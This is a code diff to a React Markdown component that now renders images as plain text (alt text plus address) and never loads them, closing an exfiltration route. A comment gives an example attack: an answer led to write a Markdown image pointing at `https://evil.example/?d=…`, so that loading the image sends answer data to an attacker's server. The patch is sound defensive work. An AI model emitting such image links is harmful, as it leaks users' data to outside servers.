@@ -15,7 +15,6 @@ import { cn } from "cn";
 import { Component } from "react";
 import type { ComponentProps, ReactElement } from "react";
 import {
-  defaultComponents,
   defaultRehypePlugins,
   Streamdown,
   useIsCodeFenceIncomplete,
@@ -36,18 +35,20 @@ import type { ExtraProps, StreamdownProps } from "streamdown";
 //   popups or navigation, it opens a URL only through a links permission
 //   of its App), so Streamdown's link, a button whose dialog opens or
 //   copies the address, would do nothing.
+// - An image is its words with its address beside them, to read, as a
+//   link is: never an <img>. The frame loads an image from any https
+//   address (core's `pageFramePolicy`, `img-src`), so an image the text
+//   names would send what the answer holds to the server it names, as
+//   its address (an answer led to write `![](https://evil.example/?d=…)`).
 // - Text past @grasp-os/shared's `markdownLimits` (very large or
 //   pathological: deep nesting, thousands of emphasis, code or bracket marks)
 //   shows as plain text, as does text Streamdown throws on: untrusted
 //   text must not freeze or crash the page for whoever opens it.
-// A page can't switch the first two off: the props that would replace or widen
-// the pipeline are the kit's (`PIPELINE`), and its link wins over a
-// page's `components`, as does Streamdown's own image.
+// A page can't switch the first three off: the props that would replace or
+// widen the pipeline are the kit's (`PIPELINE`), and its link and image
+// win over a page's `components`.
 // Upstream's `cn-markdown` class is left out: no style of the registry
-// gives it any CSS, and the lint refuses a class without any. An image
-// from another server stays an <img>, as upstream's: the frame's policy
-// (`img-src data: blob:`) refuses to load it, and Streamdown shows that
-// it isn't available.
+// gives it any CSS, and the lint refuses a class without any.
 
 const languageClass = /language-(?<language>\S+)/u;
 
@@ -137,6 +138,24 @@ function MarkdownLink({ href, children }: ComponentProps<"a"> & ExtraProps) {
           {children} ({href})
         </>
       )}
+    </span>
+  );
+}
+
+/**
+ * An image as its words and its address, to read, never loaded: the
+ * address is the text's, so loading it would hand the server it names
+ * whatever the text put in it. Streamdown's sanitizer took an unsafe
+ * address (`javascript:`, `data:`) out before, and shows its words.
+ */
+function MarkdownImage({ src, alt }: ComponentProps<"img"> & ExtraProps) {
+  const address = typeof src === "string" ? src : "";
+  const words = alt ?? "";
+  return (
+    <span className="wrap-anywhere" data-slot="markdown-image">
+      {address === "" || words === ""
+        ? words || address
+        : `${words} (${address})`}
     </span>
   );
 }
@@ -262,11 +281,12 @@ function Markdown({
         {...props}
         {...PIPELINE}
         // A page's components restyle the elements; the kit's link and
-        // image win, so no page turns an address in the text into a link.
+        // image win, so no page turns an address in the text into a link
+        // or an image it loads.
         components={{
           ...components,
           a: MarkdownLink,
-          img: defaultComponents.img,
+          img: MarkdownImage,
         }}
       >
         {children}
